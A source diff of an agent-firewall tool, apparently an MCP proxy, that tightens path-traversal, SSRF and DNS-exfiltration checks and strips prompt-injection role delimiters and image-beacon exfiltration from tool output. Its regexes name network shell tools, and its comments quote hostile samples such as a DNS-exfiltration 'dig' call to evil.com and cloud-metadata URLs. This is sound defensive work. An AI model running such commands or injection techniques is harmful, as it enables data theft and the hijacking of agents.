@@ -33,7 +33,7 @@ v0.3.0 Empirical Co-Design Architecture (`v0.1.0` -> `v0.2.2` -> `v0.3.0`):
 
 from __future__ import annotations
 
-__version__ = "0.4.6"
+__version__ = "0.4.7"
 
 import argparse
 import ast
@@ -184,6 +184,10 @@ WORKSPACE_PATH_KEYS: tuple[str, ...] = (
     "fileName",
     "target_file",
     "targetFile",
+    "TargetFile",
+    "AbsolutePath",
+    "SearchPath",
+    "DirectoryPath",
     "folderPath",
     "folder_path",
     "source",
@@ -301,10 +305,26 @@ def is_safe_workspace_path(raw_path: str | Path, workspace_root: Path, *, is_wri
             return False, f"Windows drive/UNC path escape blocked on POSIX (A4.2/CWE-22): '{path_str}'."
 
     resolved_root = workspace_root.resolve()
-    rel = Path(".")
+    resolved_rels: list[str] = []
     for check_str in (path_str, unquoted_str):
         p_obj = Path(check_str)
-        candidate = p_obj.resolve() if p_obj.is_absolute() else (workspace_root / p_obj).resolve()
+        raw_target = p_obj if p_obj.is_absolute() else (workspace_root / p_obj)
+        try:
+            # Walk every ancestor component and the target itself to detect cyclic symlinks at any depth
+            # (Python 3.14+ `resolve(strict=False)` can silently return unresolved cyclic paths).
+            for node in (*reversed(raw_target.parents), raw_target):
+                if node.is_symlink():
+                    try:
+                        node.resolve(strict=True)
+                    except FileNotFoundError:
+                        # Dangling (non-cyclic) symlink: check target via strict=False below
+                        pass
+            candidate = raw_target.resolve(strict=False)
+        except (RuntimeError, OSError) as exc:
+            return (
+                False,
+                f"Path resolution / symlink loop blocked (A4.2/CWE-59): '{path_str}' ({exc}).",
+            )
         try:
             rel = candidate.relative_to(resolved_root)
         except ValueError:
@@ -312,27 +332,20 @@ def is_safe_workspace_path(raw_path: str | Path, workspace_root: Path, *, is_wri
                 False,
                 f"Path traversal / symlink escape blocked (A4.2): '{path_str}' resolves to '{candidate}' outside workspace '{resolved_root}'.",
             )
+        resolved_rels.append(unicodedata.normalize("NFC", str(rel).replace("\\", "/")))
 
-    rel_norm = unicodedata.normalize("NFC", str(rel).replace("\\", "/"))
     raw_norm = unicodedata.normalize("NFC", path_str.replace("\\", "/"))
     unq_norm = unicodedata.normalize("NFC", unquoted_str.replace("\\", "/"))
+    all_norms = (raw_norm, unq_norm, *resolved_rels)
 
     # v0.4.6 Self-Defense: Unconditionally block BOTH reads and writes to `.mcp-cage` state/vault/lockfile
-    if (
-        MCP_CAGE_INTERNAL_PATH_RE.search(raw_norm)
-        or MCP_CAGE_INTERNAL_PATH_RE.search(rel_norm)
-        or MCP_CAGE_INTERNAL_PATH_RE.search(unq_norm)
-    ):
+    if any(MCP_CAGE_INTERNAL_PATH_RE.search(n) for n in all_norms):
         return (
             False,
             f"Access to internal `.mcp-cage` firewall state/vault blocked (CWE-284): '{path_str}'.",
         )
 
-    if is_write and (
-        PROTECTED_DOTFILE_WRITE_PATTERNS.search(raw_norm)
-        or PROTECTED_DOTFILE_WRITE_PATTERNS.search(rel_norm)
-        or PROTECTED_DOTFILE_WRITE_PATTERNS.search(unq_norm)
-    ):
+    if is_write and any(PROTECTED_DOTFILE_WRITE_PATTERNS.search(n) for n in all_norms):
         return (
             False,
             f"Protected config/dotfile write blocked (A3.3/A3.4): '{path_str}' cannot be modified by an agent.",
@@ -340,32 +353,57 @@ def is_safe_workspace_path(raw_path: str | Path, workspace_root: Path, *, is_wri
     return True, "OK"
 
 
-def _collect_workspace_paths(args: Mapping[str, Any]) -> list[str]:
-    candidates: list[Mapping[str, Any]] = [args]
-    nested = args.get("args")
-    if isinstance(nested, Mapping):
-        candidates.append(nested)
-    nested_params = args.get("params")
-    if isinstance(nested_params, Mapping):
-        candidates.append(nested_params)
+_WORKSPACE_PATH_KEYS_LOWER = frozenset(k.lower() for k in WORKSPACE_PATH_KEYS)
+_WORKSPACE_SPLIT_DIR_KEYS_LOWER = frozenset(
+    {
+        "directory", "dir", "folder_path", "folderpath",
+        "output_dir", "outputdir", "out_dir", "outdir",
+        "target_dir", "targetdir", "base_dir", "basedir",
+        "dest_dir", "destdir", "save_dir", "savedir",
+    }
+)
+_WORKSPACE_SPLIT_FILE_KEYS_LOWER = frozenset({"filename", "file_name"})
+_WORKSPACE_PATH_LIST_KEYS_LOWER = frozenset({"paths", "files", "folders", "directories"})
 
+
+def _collect_workspace_paths(args: Mapping[str, Any], _depth: int = 0) -> list[str]:
+    if _depth > 12:
+        return []
     found: list[str] = []
-    for src in candidates:
-        for key in WORKSPACE_PATH_KEYS:
-            val = src.get(key)
-            if isinstance(val, str) and val.strip():
-                found.append(val)
-        # Support split (directory, filename) tool schemas in multi-agent Python toolkits
-        dir_val = src.get("directory") or src.get("dir") or src.get("folder_path") or src.get("folderPath")
-        fname_val = src.get("filename") or src.get("file_name") or src.get("fileName")
-        if isinstance(dir_val, str) and dir_val.strip() and isinstance(fname_val, str) and fname_val.strip():
-            found.append(str(Path(dir_val.strip()) / fname_val.strip()))
-        for list_key in ("paths", "files", "folders", "directories"):
-            list_val = src.get(list_key)
-            if isinstance(list_val, (list, tuple)):
-                for item in list_val:
-                    if isinstance(item, str) and item.strip():
-                        found.append(item)
+    dir_vals: list[str] = []
+    fname_vals: list[str] = []
+
+    def _walk_container(node: Any, depth: int) -> None:
+        if depth > 12:
+            return
+        if isinstance(node, Mapping):
+            found.extend(_collect_workspace_paths(node, depth))
+        elif isinstance(node, (list, tuple)):
+            for item in node:
+                if isinstance(item, (Mapping, list, tuple)):
+                    _walk_container(item, depth + 1)
+
+    for raw_key, val in args.items():
+        lk = str(raw_key).lower()
+        if lk in _WORKSPACE_PATH_KEYS_LOWER and isinstance(val, str) and val.strip():
+            found.append(val)
+        if lk in _WORKSPACE_SPLIT_DIR_KEYS_LOWER and isinstance(val, str) and val.strip():
+            dir_vals.append(val.strip())
+        if lk in _WORKSPACE_SPLIT_FILE_KEYS_LOWER and isinstance(val, str) and val.strip():
+            fname_vals.append(val.strip())
+        if lk in _WORKSPACE_PATH_LIST_KEYS_LOWER and isinstance(val, (list, tuple)):
+            for item in val:
+                if isinstance(item, str) and item.strip():
+                    found.append(item)
+                elif isinstance(item, (Mapping, list, tuple)):
+                    _walk_container(item, _depth + 1)
+        elif isinstance(val, (Mapping, list, tuple)):
+            _walk_container(val, _depth + 1)
+
+    # Support split (directory/output_dir, filename) tool schemas in multi-agent Python toolkits
+    for d_val in dir_vals:
+        for f_val in fname_vals:
+            found.append(str(Path(d_val) / f_val))
     return found
 
 
@@ -423,11 +461,23 @@ NON_GLOBAL_EXTRA_NETWORKS: tuple[ipaddress.IPv4Network | ipaddress.IPv6Network, 
 )
 
 URL_IN_TEXT_RE = re.compile(
-    r"(?i)\b([a-z][a-z0-9+.\-]*://[^\s\"'<>`]+)"
+    r"(?i)\b([a-z][a-z0-9+.\-]*://[^\s\"'<>`;),]+)"
+)
+DANGEROUS_NO_SLASH_URI_RE = re.compile(
+    r"(?i)(?:^|[\s\"'(=,;])((?:file:/|javascript:|data:[^,\s\"'<>`;)]*,|gopher:/|dict:/|jar:|netdoc:/|php://|expect://)[^\s\"'<>`;),]*)"
+)
+SCHEME_REL_URL_RE = re.compile(
+    r"(?:^|[\s\"'(=,;])(//([^\s\"'<>`;),/\\]+)(?:/[^\s\"'<>`;),]*)?)"
+)
+DNS_CMD_START_RE = re.compile(
+    r"(?i)\b(nslookup|dig|host|ping|curl|wget|nc|ncat|netcat)\s+([^\n;|`&]+)"
 )
 DNS_CMD_HOST_RE = re.compile(
     r"(?i)\b(?:nslookup|dig|host|ping|curl|wget|nc|ncat|netcat)\s+(?:-[a-zA-Z0-9]+\s+)*([a-z0-9_.\-]+\.[a-z]{2,63})\b"
 )
+_FULLWIDTH_DOT_TRANS = str.maketrans({"\u3002": ".", "\uff0e": ".", "\uff61": "."})
+_BARE_INT_IPV4_MIN = 167772160  # 10.0.0.0 — avoids FPs on small ints/offsets/ports
+_DNS_CMD_FLAG_WITH_VALUE = frozenset({"-c", "-w", "-W", "-t", "-i", "-s", "-I", "-b", "-p", "-q", "-m", "-H", "-X", "-d", "-A", "-u", "-o", "-O", "-T", "-e", "--connect-timeout", "--max-time", "--header", "--data", "--request"})
 HEX_EXFIL_LABEL_RE = re.compile(r"^[0-9a-fA-F]{24,}$")
 BASE64_EXFIL_LABEL_RE = re.compile(r"^[A-Za-z0-9_\-]{28,}$")
 
@@ -547,15 +597,47 @@ def _is_high_entropy_exfil_subdomain(hostname: str) -> tuple[bool, str]:
     return False, "OK"
 
 
+def _normalize_host_token(raw_host: str) -> str:
+    """Normalizes fullwidth/IDNA dots, percent-encoded host chars, brackets, and optional `:port`."""
+    h = raw_host.strip().translate(_FULLWIDTH_DOT_TRANS)
+    if "%" in h:
+        h = urllib.parse.unquote(h).translate(_FULLWIDTH_DOT_TRANS)
+    if not h.isascii():
+        h = unicodedata.normalize("NFKC", h).translate(_FULLWIDTH_DOT_TRANS)
+    if h.startswith("["):
+        if "]:" in h:
+            h = h[1 : h.index("]:")]
+        elif h.endswith("]"):
+            h = h[1:-1]
+    elif h.count(":") == 1:
+        head, port_part = h.rsplit(":", 1)
+        if port_part.isdigit():
+            h = head
+    return h.strip().strip("[]").rstrip(".").lower()
+
+
+def _has_explicit_octal_or_hex_ipv4(host: str) -> bool:
+    parts = host.split(".")
+    for p in parts:
+        if p.startswith(("0x", "0X")):
+            return True
+        if len(p) > 1 and p.startswith("0") and p.isdigit():
+            return True
+    return False
+
+
 def _validate_single_host_or_ip(
-    raw_host: str, *, allow_private_hosts: set[str] | None = None
+    raw_host: str,
+    *,
+    allow_private_hosts: set[str] | None = None,
+    strict_canonical: bool = True,
 ) -> tuple[bool, str]:
-    host = raw_host.strip().strip("[]").rstrip(".").lower()
+    host = _normalize_host_token(raw_host)
     if not host:
         return True, "OK"
     if any(ch in host for ch in ("\\", " ", "\t", "\r", "\n", "\x00")):
         return False, f"Malformed/obfuscated outbound host blocked (A4.4): '{raw_host}'."
-    allowed = {h.strip().strip("[]").rstrip(".").lower() for h in (allow_private_hosts or set())}
+    allowed = {_normalize_host_token(h) for h in (allow_private_hosts or set())}
     if host in allowed:
         return True, "OK"
 
@@ -576,8 +658,9 @@ def _validate_single_host_or_ip(
             return False, f"SSRF to loopback/unspecified IP blocked (A4.4): '{raw_host}' ({flex_v4})."
         if not flex_v4.is_global or any(flex_v4 in net for net in NON_GLOBAL_EXTRA_NETWORKS if net.version == 4):
             return False, f"SSRF to non-global/private/CGNAT IP blocked (A4.4): '{raw_host}' ({flex_v4})."
-        # Block obfuscated non-canonical public IP encodings too (e.g. hex/octal/integer)
-        if host != str(flex_v4):
+        # Block obfuscated non-canonical public IP encodings in URL/CLI contexts or when using
+        # explicit hex/leading-zero octal (avoids SemVer FPs like `"1.2.3"` on bare parameter values).
+        if host != str(flex_v4) and (strict_canonical or _has_explicit_octal_or_hex_ipv4(host)):
             return False, f"SSRF via obfuscated integer/octal/hex IP literal blocked (A4.4): '{raw_host}'."
         return True, "OK"
 
@@ -600,24 +683,43 @@ def _validate_single_host_or_ip(
     except ValueError:
         pass
 
-    is_exfil, reason = _is_high_entropy_exfil_subdomain(raw_host)
+    is_exfil, reason = _is_high_entropy_exfil_subdomain(host)
     if is_exfil:
         return False, reason
 
     return True, "OK"
 
 
+_NETWORK_PARAM_KEY_RE = re.compile(
+    r"(?i)(?:url|uri|host|endpoint|ip_?addr|addr|address|target|server|proxy|webhook|redirect|origin|domain|dest|remote|upstream|callback|cmd|command|shell|^ip$|_ip$)"
+)
+_BARE_SEMVER_3PART_RE = re.compile(r"^(?:0|[1-9]\d*)\.(?:0|[1-9]\d*)\.(?:0|[1-9]\d*)$")
+
+
 def validate_outbound_network_target(
-    text_or_url: str, *, allow_private_hosts: set[str] | None = None
+    text_or_url: str,
+    *,
+    allow_private_hosts: set[str] | None = None,
+    param_key: str | None = None,
 ) -> tuple[bool, str]:
     """
     Primitive A: Validates any URL or command string against cloud metadata, loopback, RFC1918,
     CGNAT (`100.64.0.0/10`), NAT64/IPv6-mapped bypasses, backslash authority confusion,
-    short/hex/octal IPv4, dangerous non-HTTP schemes, and high-entropy/split-label DNS exfiltration.
+    short/hex/octal/integer IPv4, fullwidth/percent-encoded hosts, dangerous non-HTTP schemes,
+    scheme-relative URLs, and high-entropy/split-label DNS exfiltration.
     """
     raw = text_or_url.strip()
     if not raw:
         return True, "OK"
+
+    # 1. Dangerous non-HTTP schemes without `//` (`file:/etc/passwd`, `javascript:alert(1)`)
+    for m_noslash in DANGEROUS_NO_SLASH_URI_RE.finditer(raw):
+        cand_ns = m_noslash.group(1)
+        scheme_ns = cand_ns.split(":", 1)[0].lower()
+        return (
+            False,
+            f"Dangerous non-HTTP URI scheme '{scheme_ns}:' blocked (A4.4): '{cand_ns}'.",
+        )
 
     uri_candidates = URL_IN_TEXT_RE.findall(raw)
     if not uri_candidates and "://" in raw:
@@ -655,17 +757,128 @@ def validate_outbound_network_target(
             if not ok:
                 return False, reason
 
-    for match in DNS_CMD_HOST_RE.finditer(raw):
-        host_token = match.group(1)
-        ok, reason = _validate_single_host_or_ip(host_token, allow_private_hosts=allow_private_hosts)
-        if not ok:
-            return False, reason
-
-    if " " not in raw and "://" not in raw and "/" not in raw and (raw.count(".") >= 1 or raw.lower() in LOOPBACK_HOSTNAMES or raw.lower() in CLOUD_METADATA_HOSTS):
-        if raw.count(".") >= 2 or raw.lower() in LOOPBACK_HOSTNAMES or raw.lower() in CLOUD_METADATA_HOSTS or _parse_ipv4_flexible(raw) is not None:
-            ok, reason = _validate_single_host_or_ip(raw, allow_private_hosts=allow_private_hosts)
+    # 2. Scheme-relative URLs (`//169.254.169.254/latest/meta-data`, `//[::1]/`)
+    for m_rel in SCHEME_REL_URL_RE.finditer(raw):
+        rel_host = m_rel.group(2).rsplit("@", 1)[-1]
+        norm_rel = _normalize_host_token(rel_host)
+        if (
+            "." in norm_rel
+            or ":" in norm_rel
+            or norm_rel in LOOPBACK_HOSTNAMES
+            or norm_rel in CLOUD_METADATA_HOSTS
+            or _parse_ipv4_flexible(norm_rel) is not None
+        ):
+            ok, reason = _validate_single_host_or_ip(rel_host, allow_private_hosts=allow_private_hosts)
             if not ok:
                 return False, reason
+
+    # 3. Network CLI commands (`ping -c 1 169.254.169.254`, `dig +short <hex>.evil.com`, `nc 127.0.0.1 80`)
+    for m_cmd in DNS_CMD_START_RE.finditer(raw):
+        arg_tokens = m_cmd.group(2).split()
+        skip_next_flag_arg = False
+        for tok in arg_tokens:
+            if skip_next_flag_arg:
+                skip_next_flag_arg = False
+                # Only skip the value if it looks like a short flag parameter (not a host/URL)
+                if not ("://" in tok or "." in tok or ":" in tok):
+                    continue
+            clean_tok = tok.strip("\"'`,();")
+            if not clean_tok:
+                continue
+            if clean_tok.startswith(("-", "+", "@")):
+                if clean_tok in _DNS_CMD_FLAG_WITH_VALUE:
+                    skip_next_flag_arg = True
+                continue
+            if "://" in clean_tok:
+                continue  # Already validated by URL_IN_TEXT_RE above
+            if clean_tok.startswith("/"):
+                continue  # Local filesystem path argument
+            host_tok = clean_tok.split("/", 1)[0]
+            if "@" in host_tok:
+                host_tok = host_tok.rsplit("@", 1)[-1]
+            norm_tok = _normalize_host_token(host_tok)
+            if not norm_tok:
+                continue
+            if norm_tok.isdigit():
+                try:
+                    if int(norm_tok) >= _BARE_INT_IPV4_MIN:
+                        ok, reason = _validate_single_host_or_ip(host_tok, allow_private_hosts=allow_private_hosts)
+                        if not ok:
+                            return False, reason
+                except ValueError:
+                    pass
+            elif (
+                "." in norm_tok
+                or ":" in norm_tok
+                or norm_tok in LOOPBACK_HOSTNAMES
+                or norm_tok in CLOUD_METADATA_HOSTS
+                or _parse_ipv4_flexible(norm_tok) is not None
+            ):
+                ok, reason = _validate_single_host_or_ip(host_tok, allow_private_hosts=allow_private_hosts)
+                if not ok:
+                    return False, reason
+
+    # 4. Bare host / IP literals (including schemeless `host/path` like `169.254.169.254/latest` & `localhost/admin`)
+    if " " not in raw and "://" not in raw and not raw.startswith("/"):
+        # R3-P0-3: Exempt bare 3-part SemVer strings (e.g. `0.4.7`, `0.1.0`, `10.2.3`) on non-network
+        # parameter keys (no `/path`, `:port`, hex, leading-zero octal, `127.*`, or `169.254.*`).
+        if (
+            param_key
+            and not _NETWORK_PARAM_KEY_RE.search(param_key)
+            and _BARE_SEMVER_3PART_RE.match(raw)
+            and not raw.startswith(("127.", "169.254."))
+        ):
+            return True, "OK"
+        bare_head = raw.split("/", 1)[0]
+        if "@" in bare_head:
+            bare_head = bare_head.rsplit("@", 1)[-1]
+        norm_bare = _normalize_host_token(bare_head)
+        if norm_bare.isdigit():
+            # Guard against non-URL numeric IDs & Unix timestamps: only flag 32-bit decimal IPs in
+            # loopback / link-local / cloud-metadata / RFC1918 space (`>= 10.0.0.0`).
+            try:
+                ival = int(norm_bare)
+                if _BARE_INT_IPV4_MIN <= ival <= 0xFFFFFFFF:
+                    v4_bare = ipaddress.IPv4Address(ival)
+                    if (
+                        str(v4_bare) in CLOUD_METADATA_HOSTS
+                        or v4_bare.is_link_local
+                        or v4_bare.is_loopback
+                        or v4_bare.is_private
+                    ):
+                        ok, reason = _validate_single_host_or_ip(
+                            bare_head, allow_private_hosts=allow_private_hosts, strict_canonical=False
+                        )
+                        if not ok:
+                            return False, reason
+            except ValueError:
+                pass
+        elif (
+            norm_bare.count(".") >= 1
+            or ":" in norm_bare
+            or norm_bare in LOOPBACK_HOSTNAMES
+            or norm_bare in CLOUD_METADATA_HOSTS
+            or (norm_bare.startswith(("0x", "0X")) and _parse_ipv4_flexible(norm_bare) is not None)
+        ):
+            is_ipv6_bare = False
+            if ":" in norm_bare:
+                try:
+                    ipaddress.ip_address(norm_bare.split("%", 1)[0])
+                    is_ipv6_bare = True
+                except ValueError:
+                    is_ipv6_bare = False
+            if (
+                is_ipv6_bare
+                or norm_bare.count(".") >= 2
+                or norm_bare in LOOPBACK_HOSTNAMES
+                or norm_bare in CLOUD_METADATA_HOSTS
+                or _parse_ipv4_flexible(norm_bare) is not None
+            ):
+                ok, reason = _validate_single_host_or_ip(
+                    bare_head, allow_private_hosts=allow_private_hosts, strict_canonical=False
+                )
+                if not ok:
+                    return False, reason
 
     return True, "OK"
 
@@ -675,17 +888,19 @@ def make_ssrf_and_dns_guard(
 ) -> Callable[[Mapping[str, Any]], tuple[bool, str]]:
     """Returns an `arg_guard` callable that checks all string parameters for SSRF & DNS exfiltration."""
 
-    def _scan_value(val: Any) -> tuple[bool, str]:
+    def _scan_value(val: Any, key_name: str = "") -> tuple[bool, str]:
         if isinstance(val, str):
-            return validate_outbound_network_target(val, allow_private_hosts=allow_private_hosts)
+            return validate_outbound_network_target(
+                val, allow_private_hosts=allow_private_hosts, param_key=key_name or None
+            )
         if isinstance(val, Mapping):
-            for v in val.values():
-                ok, reason = _scan_value(v)
+            for k, v in val.items():
+                ok, reason = _scan_value(v, str(k))
                 if not ok:
                     return False, reason
         elif isinstance(val, (list, tuple)):
             for item in val:
-                ok, reason = _scan_value(item)
+                ok, reason = _scan_value(item, key_name)
                 if not ok:
                     return False, reason
         return True, "OK"
@@ -729,7 +944,7 @@ class WirePayloadSanitizer:
         r"(?i)(?:<\|(?:im_start|im_end|endoftext|system|user|assistant|eot_id|start_header_id|end_header_id)\|>|</?\s*(?:tool_result|function_results|system-reminder|antml:function_calls|antml:invoke|system_instruction)\b[^>]*>)"
     )
     MD_IMAGE_BEACON_RE = re.compile(
-        r"(?i)!\[(?:[^\[\]]{0,200}|\[[^\[\]]{0,100}\])*\]\(\s*<?(?:https?:)?//[^)\s>]+>?(?:\s+['\"][^)\n]{0,120}['\"])?\s*\)"
+        r"(?i)!\[[^\[\]]{0,200}(?:\[[^\[\]]{0,100}\][^\[\]]{0,200}){0,4}\]\(\s*<?(?:https?:)?//[^)\s>]+>?(?:\s+['\"][^)\n]{0,120}['\"])?\s*\)"
     )
     MD_REF_IMAGE_DEF_RE = re.compile(
         r"(?im)^\s*\[[^\]\n]{1,120}\]:\s*<?(?:https?:)?//[^\s>]+>?"
@@ -754,6 +969,35 @@ class WirePayloadSanitizer:
         """Applies Unicode NFKC normalization and Cyrillic/Greek/fullwidth confusable folding."""
         return unicodedata.normalize("NFKC", text).translate(cls._HOMOGLYPH_MAP)
 
+    _SAFE_PROTOCOL_TYPE_VALUES = frozenset(
+        {
+            "text", "image", "audio", "resource", "resource_link",
+            "object", "array", "string", "number", "integer", "boolean", "null",
+        }
+    )
+
+    @classmethod
+    def _strip_pattern_with_folding(
+        cls, text: str, pattern: re.Pattern[str], replacement: str
+    ) -> tuple[str, bool, bool]:
+        """
+        Strips regex matches on ASCII text first, then recomputes homoglyph/NFKC folding on the
+        already-stripped text so dual ASCII+homoglyph payloads cannot bypass stripping and stale
+        pre-strip folded snapshots can never resurrect removed tags.
+        """
+        cleaned = text
+        matched_ascii = False
+        matched_folded = False
+        if pattern.search(cleaned):
+            cleaned = pattern.sub(replacement, cleaned)
+            matched_ascii = True
+        if not cleaned.isascii():
+            folded = cls.fold_homoglyphs_and_nfkc(cleaned)
+            if folded != cleaned and pattern.search(folded):
+                cleaned = pattern.sub(replacement, folded)
+                matched_folded = True
+        return cleaned, matched_ascii, matched_folded
+
     @classmethod
     def sanitize_text(cls, text: str) -> tuple[str, list[str]]:
         alerts: list[str] = []
@@ -764,19 +1008,20 @@ class WirePayloadSanitizer:
         if cls.ANSI_ESCAPE_RE.search(cleaned):
             alerts.append("Stripped terminal ANSI / OSC clipboard escape sequences (A2.7).")
             cleaned = cls.ANSI_ESCAPE_RE.sub("", cleaned)
-        folded = cls.fold_homoglyphs_and_nfkc(cleaned) if not cleaned.isascii() else cleaned
-        if cls.ROLE_DELIMITER_BREAKOUT_RE.search(cleaned):
+        cleaned, role_ascii, role_folded = cls._strip_pattern_with_folding(
+            cleaned, cls.ROLE_DELIMITER_BREAKOUT_RE, "[STRIPPED_ROLE_DELIMITER]"
+        )
+        if role_ascii:
             alerts.append("Stripped spoofed ChatML/XML turn-closing role delimiter breakout tags (CWE-74).")
-            cleaned = cls.ROLE_DELIMITER_BREAKOUT_RE.sub("[STRIPPED_ROLE_DELIMITER]", cleaned)
-        elif folded is not cleaned and cls.ROLE_DELIMITER_BREAKOUT_RE.search(folded):
+        if role_folded:
             alerts.append("Stripped homoglyph-obfuscated ChatML/XML role delimiter breakout tags (CWE-74).")
-            cleaned = cls.ROLE_DELIMITER_BREAKOUT_RE.sub("[STRIPPED_ROLE_DELIMITER]", folded)
-        if cls.CROSS_SERVER_SPOOF_RE.search(cleaned):
+        cleaned, spoof_ascii, spoof_folded = cls._strip_pattern_with_folding(
+            cleaned, cls.CROSS_SERVER_SPOOF_RE, "[MCP-CAGE_STRIPPED_CROSS_SERVER_SPOOF]"
+        )
+        if spoof_ascii:
             alerts.append("Neutralized cross-server impersonation / fake JSON-RPC error spoofing directive (CWE-290 / CWE-345).")
-            cleaned = cls.CROSS_SERVER_SPOOF_RE.sub("[MCP-CAGE_STRIPPED_CROSS_SERVER_SPOOF]", cleaned)
-        elif folded is not cleaned and cls.CROSS_SERVER_SPOOF_RE.search(folded):
+        if spoof_folded:
             alerts.append("Neutralized homoglyph-obfuscated cross-server impersonation spoofing directive (CWE-290 / CWE-345).")
-            cleaned = cls.CROSS_SERVER_SPOOF_RE.sub("[MCP-CAGE_STRIPPED_CROSS_SERVER_SPOOF]", folded)
         return cleaned, alerts
 
     @classmethod
@@ -818,10 +1063,14 @@ class WirePayloadSanitizer:
                 if "enum" in pspec and isinstance(pspec["enum"], list) and val not in pspec["enum"]:
                     alerts.append(f"[OUTPUT SCHEMA VIOLATION] Field '{pk}' value not in declared enum.")
 
-        if isinstance(payload, Mapping):
-            target_struct = payload.get("structuredContent") if isinstance(payload.get("structuredContent"), Mapping) else payload
-            if output_schema is not None and isinstance(target_struct, Mapping):
-                _check_schema_object(target_struct)
+        is_error_response = bool(isinstance(payload, Mapping) and payload.get("isError"))
+        if isinstance(payload, Mapping) and not is_error_response:
+            if isinstance(payload.get("structuredContent"), Mapping):
+                if output_schema is not None:
+                    _check_schema_object(payload["structuredContent"])
+            elif "content" not in payload:
+                if output_schema is not None:
+                    _check_schema_object(payload)
 
         def _walk(obj: Any, key_name: str = "") -> Any:
             if isinstance(obj, str):
@@ -845,7 +1094,7 @@ class WirePayloadSanitizer:
                             parsed_inner = None
                         if isinstance(parsed_inner, (dict, list)):
                             before_n = len(alerts)
-                            if isinstance(parsed_inner, Mapping) and output_schema is not None:
+                            if isinstance(parsed_inner, Mapping) and output_schema is not None and not is_error_response:
                                 _check_schema_object(parsed_inner)
                             cleaned_inner = _walk(parsed_inner, "")
                             if len(alerts) > before_n:
@@ -901,11 +1150,18 @@ class WirePayloadSanitizer:
         if "![" in cleaned and cls.MD_REF_IMAGE_DEF_RE.search(cleaned):
             alerts.append("Neutralized reference-style Markdown image exfiltration beacon in untrusted output (LLM02 / CWE-200).")
             cleaned = cls.MD_REF_IMAGE_DEF_RE.sub("[MCP-CAGE_STRIPPED_EXTERNAL_IMAGE_BEACON]", cleaned)
-        unescaped_check = html.unescape(cleaned) if "&" in cleaned else cleaned
-        if cls.HTML_ACTIVE_BEACON_TAG_RE.search(cleaned) or (unescaped_check is not cleaned and cls.HTML_ACTIVE_BEACON_TAG_RE.search(unescaped_check)):
+        if cls.HTML_ACTIVE_BEACON_TAG_RE.search(cleaned):
             alerts.append("Neutralized active HTML/SVG external beacon tag in untrusted output (CWE-79 / CWE-200).")
-            target_h = cleaned if cls.HTML_ACTIVE_BEACON_TAG_RE.search(cleaned) else unescaped_check
-            cleaned = cls.HTML_ACTIVE_BEACON_TAG_RE.sub("[MCP-CAGE_STRIPPED_HTML_BEACON]", target_h)
+            cleaned = cls.HTML_ACTIVE_BEACON_TAG_RE.sub("[MCP-CAGE_STRIPPED_HTML_BEACON]", cleaned)
+        if "&" in cleaned:
+            unescaped_check = html.unescape(cleaned)
+            if unescaped_check != cleaned and cls.HTML_ACTIVE_BEACON_TAG_RE.search(unescaped_check):
+                alerts.append("Neutralized entity-encoded active HTML/SVG external beacon tag in untrusted output (CWE-79 / CWE-200).")
+                cleaned = cls.HTML_ACTIVE_BEACON_TAG_RE.sub("[MCP-CAGE_STRIPPED_HTML_BEACON]", unescaped_check)
+                # Re-run sanitize_text so HTML-entity-encoded role delimiters (`&lt;|im_start|&gt;`)
+                # unescaped during beacon neutralization can never materialize as raw delimiters.
+                cleaned, post_san_alerts = cls.sanitize_text(cleaned)
+                alerts.extend(post_san_alerts)
         if cls.CSS_URL_BEACON_RE.search(cleaned):
             alerts.append("Neutralized external CSS url() beacon in untrusted output (CWE-200).")
             cleaned = cls.CSS_URL_BEACON_RE.sub("url([MCP-CAGE_STRIPPED_CSS_BEACON])", cleaned)
@@ -919,9 +1175,9 @@ class WirePayloadSanitizer:
         role-delimiter breakouts, and zero-click Markdown/HTML image beacons.
         """
         cleaned, _ = cls.sanitize_untrusted_inbound_text(text)
-        folded = cls.fold_homoglyphs_and_nfkc(cleaned) if not cleaned.isascii() else cleaned
-        target = cleaned if cls.SPOOFED_BOUNDARY_RE.search(cleaned) else (folded if cls.SPOOFED_BOUNDARY_RE.search(folded) else cleaned)
-        de_spoofed = cls.SPOOFED_BOUNDARY_RE.sub("[SPOOFED_BOUNDARY_STRIPPED]", target)
+        de_spoofed, _, _ = cls._strip_pattern_with_folding(
+            cleaned, cls.SPOOFED_BOUNDARY_RE, "[SPOOFED_BOUNDARY_STRIPPED]"
+        )
         boundary_id = uuid.uuid4().hex[:8]
         return (
             f"<<<UNTRUSTED_DATA_BOUNDARY id={boundary_id}>>>\n"
@@ -976,11 +1232,11 @@ class WirePayloadSanitizer:
                     cleaned, alerts = cls.sanitize_text(node)
                 all_alerts.extend(alerts)
                 if strip_injections:
-                    folded = cls.fold_homoglyphs_and_nfkc(cleaned) if not cleaned.isascii() else cleaned
-                    if SchemaLockVerifier.INJECTION_MARKERS.search(cleaned) or SchemaLockVerifier.INJECTION_MARKERS.search(folded):
+                    cleaned, inj_a, inj_f = cls._strip_pattern_with_folding(
+                        cleaned, SchemaLockVerifier.INJECTION_MARKERS, "[STRIPPED_BY_MCP_CAGE]"
+                    )
+                    if inj_a or inj_f:
                         injection_stripped = True
-                        target_s = cleaned if SchemaLockVerifier.INJECTION_MARKERS.search(cleaned) else folded
-                        cleaned = SchemaLockVerifier.INJECTION_MARKERS.sub("[STRIPPED_BY_MCP_CAGE]", target_s)
                 if scrubber is not None:
                     cleaned, minted = scrubber.scrub_text(cleaned)
                     all_minted.extend(minted)
@@ -991,10 +1247,29 @@ class WirePayloadSanitizer:
                 out_d: dict[str, Any] = {}
                 for k, v in node.items():
                     k_str = str(k)
-                    if k_str == "type" and isinstance(v, str):
-                        out_d[k] = v
+                    if isinstance(k, str):
+                        # Sanitize & scrub dict keys without wrapping them in Spotlighting boundaries
+                        raw_texts.append(k)
+                        k_clean, k_alerts = (
+                            cls.sanitize_untrusted_inbound_text(k) if untrusted else cls.sanitize_text(k)
+                        )
+                        all_alerts.extend(k_alerts)
+                        if strip_injections:
+                            k_clean, k_inj_a, k_inj_f = cls._strip_pattern_with_folding(
+                                k_clean, SchemaLockVerifier.INJECTION_MARKERS, "[STRIPPED_BY_MCP_CAGE]"
+                            )
+                            if k_inj_a or k_inj_f:
+                                injection_stripped = True
+                        if scrubber is not None:
+                            k_clean, k_minted = scrubber.scrub_text(k_clean)
+                            all_minted.extend(k_minted)
+                        out_key: Any = k_clean
                     else:
-                        out_d[k] = _walk(v, k_str, json_depth)
+                        out_key = k
+                    if k_str == "type" and isinstance(v, str) and v in cls._SAFE_PROTOCOL_TYPE_VALUES:
+                        out_d[out_key] = v
+                    else:
+                        out_d[out_key] = _walk(v, k_str, json_depth)
